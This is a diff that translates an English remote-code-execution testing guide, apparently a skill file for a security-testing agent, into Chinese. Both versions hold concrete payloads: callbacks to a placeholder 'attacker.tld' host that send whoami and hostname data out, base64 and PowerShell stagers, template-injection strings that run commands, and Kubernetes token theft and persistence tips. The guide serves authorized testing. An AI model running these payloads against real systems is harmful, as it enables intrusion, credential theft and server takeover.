@@ -1,45 +1,45 @@
 ---
 name: rce
-description: RCE testing covering command injection, deserialization, template injection, and code evaluation
+description: 覆盖命令注入、反序列化、模板注入和代码执行的RCE测试
 ---
 
-# RCE
+# RCE（远程代码执行）
 
-Remote code execution leads to full server control when input reaches code execution primitives: OS command wrappers, dynamic evaluators, template engines, deserializers, media pipelines, and build/runtime tooling. Focus on quiet, portable oracles and chain to stable shells only when needed.
+当用户输入能够触及代码执行基元（如操作系统命令封装器、动态求值器、模板引擎、反序列化器、媒体处理管道以及构建/运行时工具链）时，远程代码执行会导致服务器被完全控制。重点在于使用隐蔽、可移植的探测方法，仅在必要时才链式调用以获得稳定交互式控制。
 
-## Attack Surface
+## 攻击面
 
-**Command Execution**
-- OS command execution via wrappers (shells, system utilities, CLIs)
+**命令执行**
+- 通过封装器（Shell、系统工具、CLI）执行操作系统命令
 
-**Dynamic Evaluation**
-- Template engines, expression languages, eval/vm
+**动态求值**
+- 模板引擎、表达式语言、eval/vm
 
-**Deserialization**
-- Insecure deserialization and gadget chains across languages
+**反序列化**
+- 不安全的反序列化及跨语言的 Gadget 链
 
-**Media Pipelines**
-- ImageMagick, Ghostscript, ExifTool, LaTeX, ffmpeg
+**媒体处理管道**
+- ImageMagick、Ghostscript、ExifTool、LaTeX、ffmpeg
 
-**SSRF Chains**
-- Internal services exposing execution primitives (FastCGI, Redis)
+**SSRF 链式攻击**
+- 内部服务暴露的执行基元（FastCGI、Redis）
 
-**Container Escalation**
-- App RCE to node/cluster compromise via Docker/Kubernetes
+**容器逃逸**
+- 应用RCE升级为节点/集群沦陷（通过Docker/Kubernetes）
 
-## Detection Channels
+## 检测通道
 
-### Time-Based
+### 基于时间的检测
 
 **Unix**
-- `;sleep 1`, `` `sleep 1` ``, `|| sleep 1`
-- Gate delays with short subcommands to reduce noise
+- `;sleep 1`，`` `sleep 1` ``，`|| sleep 1`
+- 使用短子命令的门控延迟以减少噪音
 
 **Windows**
-- CMD: `& timeout /t 2 &`, `ping -n 2 127.0.0.1`
-- PowerShell: `Start-Sleep -s 2`
+- CMD：`& timeout /t 2 &`，`ping -n 2 127.0.0.1`
+- PowerShell：`Start-Sleep -s 2`
 
-### OAST
+### OAST（带外交互检测）
 
 **DNS**
 ```bash
@@ -51,49 +51,49 @@ nslookup $(whoami).x.attacker.tld
 curl https://attacker.tld/$(hostname)
 ```
 
-### Output-Based
+### 基于输出的检测
 
-**Direct**
+**直接输出**
 ```bash
 ;id;uname -a;whoami
 ```
 
-**Encoded**
+**编码输出**
 ```bash
 ;(id;hostname)|base64
 ```
 
-## Key Vulnerabilities
+## 关键漏洞类型
 
-### Command Injection
+### 命令注入
 
-**Delimiters and Operators**
-- Unix: `; | || & && `cmd` $(cmd) $() ${IFS}` newline/tab
-- Windows: `& | || ^`
+**分隔符与操作符**
+- Unix：`; | || & && `cmd` $(cmd) $() ${IFS}` 换行符/制表符
+- Windows：`& | || ^`
 
-**Argument Injection**
-- Inject flags/filenames into CLI arguments (e.g., `--output=/tmp/x`, `--config=`)
-- Break out of quoted segments by alternating quotes and escapes
-- Environment expansion: `$PATH`, `${HOME}`, command substitution
-- Windows: `%TEMP%`, `!VAR!`, PowerShell `$(...)`
+**参数注入**
+- 向CLI参数注入标志位/文件名（例如 `--output=/tmp/x`，`--config=`）
+- 通过交替使用引号和转义符跳出引号包裹的片段
+- 环境变量展开：`$PATH`、`${HOME}`、命令替换
+- Windows：`%TEMP%`、`!VAR!`、PowerShell `$(...)`
 
-**Path and Builtin Confusion**
-- Force absolute paths (`/usr/bin/id`) vs relying on PATH
-- Use builtins or alternative tools (`printf`, `getent`) when `id` is filtered
-- Use `sh -c` or `cmd /c` wrappers to reach the shell
+**路径与内置命令混淆**
+- 使用绝对路径（`/usr/bin/id`）而非依赖PATH
+- 当 `id` 被过滤时，使用内置命令或替代工具（`printf`、`getent`）
+- 使用 `sh -c` 或 `cmd /c` 封装器以调用Shell
 
-**Evasion**
-- Whitespace/IFS: `${IFS}`, `$'\t'`, `<`
-- Token splitting: `w'h'o'a'm'i`, `w"h"o"a"m"i`
-- Variable building: `a=i;b=d; $a$b`
-- Base64 stagers: `echo payload | base64 -d | sh`
-- PowerShell: `IEX([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(...)))`
+**绕过技巧**
+- 空白字符/IFS：`${IFS}`、`$'\t'`、`<`
+- 令牌拆分：`w'h'o'a'm'i`、`w"h"o"a"m"i`
+- 变量拼接：`a=i;b=d; $a$b`
+- Base64加载器：`echo payload | base64 -d | sh`
+- PowerShell：`IEX([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String(...)))`
 
-### Template Injection
+### 模板注入
 
-Identify server-side template engines: Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
+识别服务端模板引擎：Jinja2/Twig/Blade/Freemarker/Velocity/Thymeleaf/EJS/Handlebars/Pug
 
-**Minimal Probes**
+**最小探测载荷**
 ```
 Jinja2: {{7*7}} → {{cycler.__init__.__globals__['os'].popen('id').read()}}
 Twig: {{7*7}} → {{_self.env.registerUndefinedFilterCallback('system')}}{{_self.env.getFilter('id')}}
@@ -101,32 +101,32 @@ Freemarker: ${7*7} → <#assign ex="freemarker.template.utility.Execute"?new()>$
 EJS: <%= global.process.mainModule.require('child_process').execSync('id') %>
 ```
 
-### Deserialization and EL
+### 反序列化与表达式语言
 
 **Java**
-- Gadget chains via CommonsCollections/BeanUtils/Spring
-- Tools: ysoserial
-- JNDI/LDAP chains (Log4Shell-style) when lookups are reachable
+- 通过 CommonsCollections/BeanUtils/Spring 构建 Gadget 链
+- 工具：ysoserial
+- 当可触发JNDI/LDAP查询时的JNDI/LDAP链（Log4Shell式攻击）
 
 **.NET**
 - BinaryFormatter/DataContractSerializer
-- APIs accepting untrusted ViewState without MAC
+- 接受不受信任的ViewState且无MAC校验的API
 
 **PHP**
-- `unserialize()` and PHAR metadata
-- Autoloaded gadget chains in frameworks and plugins
+- `unserialize()` 和 PHAR 元数据
+- 框架和插件中的自动加载 Gadget 链
 
 **Python/Ruby**
-- pickle, `yaml.load`/`unsafe_load`, Marshal
-- Auto-deserialization in message queues/caches
+- pickle、`yaml.load`/`unsafe_load`、Marshal
+- 消息队列/缓存中的自动反序列化
 
-**Expression Languages**
-- OGNL/SpEL/MVEL/EL reaching Runtime/ProcessBuilder/exec
+**表达式语言**
+- OGNL/SpEL/MVEL/EL 能够访问 Runtime/ProcessBuilder/exec
 
-### Media and Document Pipelines
+### 媒体与文档处理管道
 
 **ImageMagick/GraphicsMagick**
-- policy.xml may limit delegates; still test legacy vectors
+- policy.xml 可能限制委托程序；仍需测试传统攻击向量
 ```
 push graphic-context
 fill 'url(https://x.tld/a"|id>/tmp/o")'
@@ -134,105 +134,105 @@ pop graphic-context
 ```
 
 **Ghostscript**
-- PostScript in PDFs/PS: `%pipe%id` file operators
+- PDF/PS 中的 PostScript：`%pipe%id` 文件操作符
 
 **ExifTool**
-- Crafted metadata invoking external tools or library bugs
+- 构造的元数据调用外部工具或触发库漏洞
 
 **LaTeX**
-- `\write18`/`--shell-escape`, `\input` piping; pandoc filters
+- `\write18`/`--shell-escape`、`\input` 管道；pandoc 过滤器
 
 **ffmpeg**
-- concat/protocol tricks mediated by compile-time flags
+- 由编译时标志决定的 concat/protocol 技巧
 
-### SSRF to RCE
+### SSRF 到 RCE
 
 **FastCGI**
-- `gopher://` to php-fpm (build FPM records to invoke system/exec)
+- `gopher://` 到 php-fpm（构造FPM记录以调用 system/exec）
 
 **Redis**
-- `gopher://` write cron/authorized_keys or webroot
-- Module load when allowed
+- `gopher://` 写入 crontab/authorized_keys 或 webroot
+- 允许情况下的模块加载
 
-**Admin Interfaces**
-- Jenkins script console, Spark UI, Jupyter kernels reachable internally
+**管理接口**
+- Jenkins 脚本控制台、Spark UI、内部可达的 Jupyter 内核
 
-### Container and Kubernetes
+### 容器与 Kubernetes
 
 **Docker**
-- From app RCE, inspect `/.dockerenv`, `/proc/1/cgroup`
-- Enumerate mounts and capabilities: `capsh --print`
-- Abuses: mounted docker.sock, hostPath mounts, privileged containers
-- Write to `/proc/sys/kernel/core_pattern` or mount host with `--privileged`
+- 从应用RCE出发，检查 `/.dockerenv`、`/proc/1/cgroup`
+- 枚举挂载点和能力：`capsh --print`
+- 可利用点：已挂载的 docker.sock、hostPath 挂载、特权容器
+- 写入 `/proc/sys/kernel/core_pattern` 或使用 `--privileged` 挂载宿主机
 
 **Kubernetes**
-- Steal service account token from `/var/run/secrets/kubernetes.io/serviceaccount`
-- Query API for pods/secrets; enumerate RBAC
-- Talk to kubelet on 10250/10255; exec into pods
-- Escalate via privileged pods, hostPath mounts, or daemonsets
+- 从 `/var/run/secrets/kubernetes.io/serviceaccount` 窃取服务账号令牌
+- 查询 API 获取 Pods/Secrets；枚举 RBAC
+- 与 kubelet（10250/10255 端口）通信；在 Pod 中执行命令
+- 通过特权 Pod、hostPath 挂载或 DaemonSet 实现权限提升
 
-## Bypass Techniques
+## 绕过技术
 
-**Encoding Differentials**
-- URL encoding, Unicode normalization, comment insertion, mixed case
-- Request smuggling to reach alternate parsers
+**编码差异**
+- URL 编码、Unicode 归一化、注释插入、大小写混合
+- 请求走私以访问不同的解析器
 
-**Binary Alternatives**
-- Absolute paths and alternate binaries (busybox, sh, env)
-- Windows variations (PowerShell vs CMD)
-- Constrained language bypasses
+**二进制替代**
+- 绝对路径和替代二进制文件（busybox、sh、env）
+- Windows 变体（PowerShell 与 CMD）
+- 受限语言环境绕过
 
-## Post-Exploitation
+## 后渗透利用
 
-**Privilege Escalation**
-- `sudo -l`; SUID binaries; capabilities (`getcap -r / 2>/dev/null`)
+**权限提升**
+- `sudo -l`；SUID 二进制文件；能力查看（`getcap -r / 2>/dev/null`）
 
-**Persistence**
-- cron/systemd/user services; web shell behind auth
-- Plugin hooks; supply chain in CI/CD
+**持久化**
+- crontab/systemd/用户服务；需认证的 Web Shell
+- 插件钩子；CI/CD 供应链
 
-**Lateral Movement**
-- SSH keys, cloud metadata credentials, internal service tokens
+**横向移动**
+- SSH 密钥、云元数据凭据、内部服务令牌
 
-## Testing Methodology
+## 测试方法论
 
-1. **Identify sinks** - Command wrappers, template rendering, deserialization, file converters, report generators, plugin hooks
-2. **Establish oracle** - Timing, DNS/HTTP callbacks, or deterministic output diffs (length/ETag)
-3. **Confirm context** - User, working directory, PATH, shell, SELinux/AppArmor, containerization
-4. **Map boundaries** - Read/write locations, outbound egress
-5. **Progress to control** - File write, scheduled execution, service restart hooks
+1. **识别注入点** - 命令封装器、模板渲染、反序列化、文件转换器、报告生成器、插件钩子
+2. **建立检测方式** - 时序、DNS/HTTP 回调、或确定性输出差异（长度/ETag）
+3. **确认上下文** - 用户、工作目录、PATH、Shell、SELinux/AppArmor、容器化状态
+4. **映射边界** - 读写位置、出站出口
+5. **逐步实现控制** - 文件写入、计划执行、服务重启钩子
 
-## Validation
+## 验证
 
-1. Provide a minimal, reliable oracle (DNS/HTTP/timing) proving code execution
-2. Show command context (uid, gid, cwd, env) and controlled output
-3. Demonstrate persistence or file write under application constraints
-4. If containerized, prove boundary crossing attempts (host files, kube APIs) and whether they succeed
-5. Keep PoCs minimal and reproducible across runs and transports
+1. 提供一个最小、可靠的探测方式（DNS/HTTP/时序），证明代码执行能力
+2. 展示命令上下文（uid、gid、cwd、env）及受控输出
+3. 在应用约束条件下展示持久化或文件写入能力
+4. 如果处于容器环境中，证明边界穿越尝试（宿主机文件、Kube API）及其成功与否
+5. 保持 PoC 最小化，并能跨传输方式和运行环境可重现
 
-## False Positives
+## 误报判定
 
-- Only crashes or timeouts without controlled behavior
-- Filtered execution of a limited command subset with no attacker-controlled args
-- Sandboxed interpreters executing in a restricted VM with no IO or process spawn
-- Simulated outputs not derived from executed commands
+- 仅产生崩溃或超时而无受控行为
+- 过滤后仅能执行有限命令子集，且无攻击者可控参数
+- 沙箱化解释器在受限VM中运行，无IO或进程创建能力
+- 模拟输出并非来自实际执行的命令
 
-## Impact
+## 影响
 
-- Remote system control under application user; potential privilege escalation to root
-- Data theft, encryption/signing key compromise, supply-chain insertion, lateral movement
-- Cluster compromise when combined with container/Kubernetes misconfigurations
+- 以应用用户身份实现的远程系统控制；可能提权至 root
+- 数据窃取、加密/签名密钥泄露、供应链植入、横向移动
+- 结合容器/Kubernetes 配置不当可导致集群沦陷
 
-## Pro Tips
+## 专家技巧
 
-1. Prefer OAST oracles; avoid long sleeps—short gated delays reduce noise
-2. When command injection is weak, pivot to file write or deserialization/SSTI paths
-3. Treat converters/renderers as first-class sinks; many run out-of-process with powerful delegates
-4. For Java/.NET, enumerate classpaths/assemblies and known gadgets; verify with out-of-band payloads
-5. Confirm environment: PATH, shell, umask, SELinux/AppArmor, container caps
-6. Keep payloads portable (POSIX/BusyBox/PowerShell) and minimize dependencies
-7. Document the smallest exploit chain that proves durable impact; avoid unnecessary shell drops
+1. 优先使用 OAST 探测方式；避免长时间休眠——短门控延迟可减少噪音
+2. 当命令注入受限时，转向文件写入或反序列化/SSTI路径
+3. 将转换器/渲染器视作一类注入点；它们通常以独立进程运行并拥有强大的委托能力
+4. 对于 Java/.NET，枚举类路径/程序集和已知 Gadget；通过带外载荷验证
+5. 确认环境：PATH、Shell、umask、SELinux/AppArmor、容器能力
+6. 保持载荷的可移植性（POSIX/BusyBox/PowerShell），尽量减少外部依赖
+7. 记录能够证明持久性影响的最小结利用链；避免不必要的 Shell 交互
 
-## Summary
+## 总结
 
-RCE is a property of the execution boundary. Find the sink, establish a quiet oracle, and escalate to durable control only as far as necessary. Validate across transports and environments; defenses often differ per code path.
+RCE 是执行边界的属性。找到注入点，建立隐蔽的探测方式，仅在必要时才升级到持久控制。跨传输方式和运行环境进行验证；不同代码路径的防御措施往往各不相同。
